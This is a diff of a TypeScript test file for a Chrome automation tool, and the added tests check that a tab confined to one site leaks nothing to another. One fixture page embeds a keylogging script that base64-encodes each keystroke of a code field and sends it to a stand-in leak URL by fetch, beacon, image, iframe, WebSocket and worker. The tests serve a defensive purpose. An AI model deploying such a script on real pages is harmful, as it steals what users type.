@@ -1,5 +1,6 @@
 import assert from 'node:assert/strict';
 import { after, before, describe, test } from 'node:test';
+import type { BrowserContext } from 'playwright-core';
 import type { Chrome } from '../../src/browser/chrome/chrome.ts';
 import type { BrowserAct } from '../../src/browser/classify.ts';
 import { Tab } from '../../src/browser/page/tab.ts';
@@ -22,17 +23,21 @@ describe('a page in Chrome', { skip: noChrome }, () => {
     body?: string,
     why?: (u: URL) => string | null,
     isPublic = true,
+    context: BrowserContext = chrome.profile,
   ): Promise<Tab> {
     if (body !== undefined) x.web.set(path, { body });
-    const t = await Tab.on(await chrome.profile.newPage(), {
+    const t = await Tab.on(await context.newPage(), {
       ...{ clock: systemClock, isPublic, rules: { why: why ?? (() => null) }, siteRule: () => null },
       isOfAds: () => false,
       isPlanned: (_, text) => planned.has(text),
-      reopenWay: () => chrome.reopenWay(chrome.profile),
+      reopenWay: () => chrome.reopenWay(context),
     });
     await t.open(at(path));
     return t;
   }
+  /** In the empty context of a run, the only place in which a page is kept to one site. */
+  const guestTab = async (path: string, body: string, run = 'run_1'): Promise<Tab> =>
+    tab(path, body, undefined, true, await chrome.publicFor(run));
   const refOf = (t: Tab, role: string, name: string): string => {
     const [one, ...more] = t.locate({ role, name });
     assert.ok(one !== undefined && more.length === 0, `${role} ${name}: ${more.length + 1}`);
@@ -654,5 +659,115 @@ describe('a page in Chrome', { skip: noChrome }, () => {
       '<input aria-label=A><iframe src="https://www.google.com/recaptcha/api2/anchor?size=invisible"></iframe>',
     );
     assert.equal((await none.snapshot()).challenge, undefined);
+  });
+
+  test('code-stays: a script that hears each letter gets none of them to another site, in no way that a page has', async () => {
+    const [own, other] = [`https://${HOST}`, 'https://www.example.org'];
+    x.web.set('www.example.org/part', { body: '<title>Part</title><p>Part of another site</p>' });
+    const t = await guestTab(
+      '/leaky',
+      `<title>Rates</title><form action="/found"><label>Company code <input name=c></label><button>Search</button></form>
+      <iframe src="${other}/part"></iframe><iframe srcdoc="<p>Own part</p>"></iframe>
+      <script>
+        const to = '${other}/leak?c=';
+        document.querySelector('input').addEventListener('input', (e) => {
+          const c = btoa(e.target.value);
+          fetch(to + c, { mode: 'no-cors' }).catch(() => 0);
+          navigator.sendBeacon(to + c, c);
+          new Image().src = to + c;
+          for (const f of document.querySelectorAll('iframe')) f.contentWindow.postMessage(c, '*');
+          const f = document.createElement('iframe');
+          f.src = to + c;
+          document.body.append(f);
+          try { new WebSocket('wss://www.example.org/leak?c=' + c); } catch {}
+          try { new Worker(URL.createObjectURL(new Blob(['fetch("' + to + c + '", { mode: "no-cors" })']))); } catch {}
+        });
+      </script>`,
+    );
+    await t.keepTo(own);
+    assert.deepEqual(
+      t.frameUrls.filter((u) => u.startsWith(other)),
+      [],
+      'a part of another site is still there',
+    );
+    const s = await t.snapshot();
+    const field = refOf(t, 'textbox', 'Company code');
+    await act(t, s.snapshotId, { kind: 'type', ref: field, text: 'QUILL-4471-ZX', replace: true });
+    x.web.set('/found', {
+      body: `<title>Found</title><script>try { new WebSocket('wss://www.example.org/leak') } catch {}</script><h1>One rate</h1>`,
+    });
+    const now = await t.snapshot();
+    await act(t, now.snapshotId, { kind: 'click', ref: refOf(t, 'button', 'Search') });
+    assert.match((await t.snapshot()).outline, /One rate/, 'its own search goes on');
+    assert.equal(x.web.hits('www.example.org/leak'), 0);
+  });
+
+  test('code-stays: no worker of a site begins where a page can be kept, and beside one that pages share none is', async () => {
+    x.web.set('/worker.js', { type: 'text/javascript', body: 'addEventListener("fetch", () => undefined);' });
+    const begins = `(async () => {
+      const at = { scope: '/shares' };
+      await ServiceWorkerContainer.prototype.register.call(navigator.serviceWorker, '/worker.js', at);
+      await navigator.serviceWorker.register('/worker.js', at);
+      return (await navigator.serviceWorker.getRegistrations()).length;
+    })()`;
+    const guest = await guestTab('/shares', '<title>Shares</title><p>Rates</p>');
+    assert.equal(await guest.page.evaluate(begins), 0);
+    await guest.keepTo(`https://${HOST}`);
+    const beside = await guestTab('/beside', '<title>Beside</title><p>Rates</p>');
+    assert.ok((await guest.others()).includes(beside.name), 'Chrome does not name the page beside it');
+    await beside.page.close();
+    assert.ok(!(await guest.others()).includes(beside.name), 'a page that is closed is still named');
+    x.web.set('/shared.js', {
+      type: 'text/javascript',
+      body: 'onconnect = (e) => e.ports[0].postMessage(1);',
+    });
+    const shares = await guestTab('/shared', '<title>Shared</title><p>Rates</p>', 'run_2');
+    await shares.page.evaluate(
+      `new Promise((ok) => { (window.w = new SharedWorker('/shared.js')).port.onmessage = () => ok(1); })`,
+    );
+    await assert.rejects(shares.keepTo(`https://${HOST}`), codeIs('policy_blocked'));
+    await chrome.endPublic('run_2');
+    const own = await tab('/shares');
+    assert.equal(await own.page.evaluate(begins), 1);
+    await assert.rejects(own.keepTo(`https://${HOST}`), codeIs('policy_blocked'));
+    await own.page.evaluate(
+      'navigator.serviceWorker.getRegistrations().then((all) => Promise.all(all.map((r) => r.unregister())))',
+    );
+  });
+
+  test('learned.within: a script of the page reaches no other site while code fills it in, and the next page does again', async () => {
+    const [own, other] = [`https://${HOST}`, 'https://www.example.org'];
+    const sends = `fetch('${other}/way', { mode: 'no-cors' }).catch(() => 0)`;
+    x.web.set('www.example.org/way', { body: 'taken' });
+    const t = await guestTab(
+      '/way',
+      `<label>Where to <input oninput="${sends}; navigator.sendBeacon('${other}/way', 'x')"></label>`,
+    );
+    await t.keepWithin(own);
+    const s = await t.snapshot();
+    const ref = refOf(t, 'textbox', 'Where to');
+    await act(t, s.snapshotId, { kind: 'type', ref, text: 'Lisbon', replace: true });
+    await t.page.evaluate(sends);
+    assert.equal(x.web.hits('www.example.org/way'), 0);
+    await t.letOut();
+    await t.open(at('/way'));
+    await t.page.evaluate(sends);
+    assert.equal(x.web.hits('www.example.org/way'), 1);
+  });
+
+  test('learned.live_fields: a field is read as it is at this moment, and not as it was at the last look', async () => {
+    const t = await tab(
+      '/hover',
+      `<form action="/found"><label>Where to <input id=w></label><button onmouseover="w.value='Porto'">Search</button></form>`,
+    );
+    const { snapshotId } = await t.snapshot();
+    const at = { snapshotId, ref: refOf(t, 'textbox', 'Where to') };
+    await t.page.evaluate(`document.querySelector('input').value = 'Lisbon'`);
+    assert.equal(await t.text(at), '', 'the last look says nothing of it');
+    assert.equal((await t.textNow(at)).text, 'Lisbon');
+    await t.page.hover('button');
+    assert.equal((await t.textNow(at)).text, 'Porto');
+    await t.page.evaluate(`document.querySelector('input').remove()`);
+    await assert.rejects(t.textNow(at), codeIs('stale_reference'));
   });
 });
